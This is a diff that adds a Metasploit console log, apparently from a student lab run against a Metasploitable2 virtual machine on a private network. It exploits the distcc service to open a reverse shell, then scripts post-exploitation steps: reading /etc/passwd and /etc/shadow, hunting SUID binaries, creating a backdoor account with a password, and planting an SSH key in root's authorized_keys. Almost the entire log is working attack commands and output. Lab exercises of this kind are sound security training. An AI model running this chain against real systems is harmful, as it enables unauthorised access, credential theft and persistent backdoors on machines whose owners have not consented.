@@ -1,0 +1,100 @@
+[1m[34m[*][0m Spooling to file /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/E05_distcc.log...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> setg LHOST 192.168.153.129
+[0mLHOST => 192.168.153.129
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> setg LPORT 4444
+[0mLPORT => 4444
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> setg ExitOnSession false
+[0mExitOnSession => false
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> use exploit/unix/misc/distcc_exec
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_bash
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> set RHOSTS 192.168.153.136
+[0mRHOSTS => 192.168.153.136
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> set RPORT 3632
+[0mRPORT => 3632
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> set PAYLOAD cmd/unix/reverse
+[0mPAYLOAD => cmd/unix/reverse
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> run -j
+[0m[1m[34m[*][0m Exploit running as background job 0.
+[1m[34m[*][0m Exploit completed, but no session was created.
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 30
+[0m[1m[34m[*][0m Started reverse TCP double handler on 192.168.153.129:4444 
+[1m[34m[*][0m Accepted the first client connection...
+[1m[34m[*][0m Accepted the second client connection...
+[1m[34m[*][0m Command: echo 8TR5Ul8fjajosxJV;
+[1m[34m[*][0m Writing to socket A
+[1m[34m[*][0m Writing to socket B
+[1m[34m[*][0m Reading from sockets...
+[1m[34m[*][0m Accepted the first client connection...
+[1m[34m[*][0m Reading from socket B
+[1m[34m[*][0m B: "8TR5Ul8fjajosxJV\r\n"
+[1m[34m[*][0m Matching...
+[1m[34m[*][0m A is input...
+[1m[34m[*][0m Command shell session 1 opened (192.168.153.129:4444 -> 192.168.153.136:56939) at 2026-11-29 15:35:01 -0500
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               192.168.153.129:4444 -> 192.168.153.136:56939 (192.168.153.136)
+
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'id' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'uname -a' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'hostname' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'cat /etc/issue' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'cat /etc/passwd' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'cat /etc/shadow' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'netstat -antp' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'ps aux' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'find / -perm -4000 -type f 2>/dev/null' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'useradd -m -s /bin/bash forensic_evidence 2>/dev/null' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'echo 'forensic_evidence:Password123!' | chpasswd 2>/dev/null' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'echo 'EXPLOITED_BY_MEMBER1' > /tmp/forensic_marker.txt' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'cat /tmp/forensic_marker.txt' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'mkdir -p /root/.ssh' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC_kali_key' >> /root/.ssh/authorized_keys' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -C 'cat /root/.ssh/authorized_keys' -i 1
+[0m[1m[31m[-][0m Session #1 is not a Meterpreter shell. Skipping...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sleep 4
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               192.168.153.129:4444 -> 192.168.153.136:56939 (192.168.153.136)
+
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/E05_distcc.rc)> spool off
+[0m
